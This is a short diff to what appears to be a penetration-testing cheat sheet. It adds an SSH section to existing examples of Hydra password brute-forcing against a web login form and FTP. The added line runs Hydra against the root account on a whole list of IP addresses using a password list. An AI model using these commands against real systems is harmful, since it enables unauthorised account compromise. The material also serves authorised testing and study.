@@ -1189,6 +1189,11 @@ HTTP Post Forms
 `hydra 192.168.1.69 http-post-form "/w3af/bruteforce/form_login/dataReceptor.php:user=^USER^&pass=^PASS^:Bad login" \`
 `-L users.txt -P pass.txt -t 10 -w 30 -o hydra-http-post-attack.txt`
 
+SSH
+
+`hydra -l root -M /path/to/ip/list.txt -P /path/to/passwordlist.txt ssh -t 4`
+
+
 FTP
 
 `hydra -L Usernames.txt -P Passwords.txt ftp://[IP]`
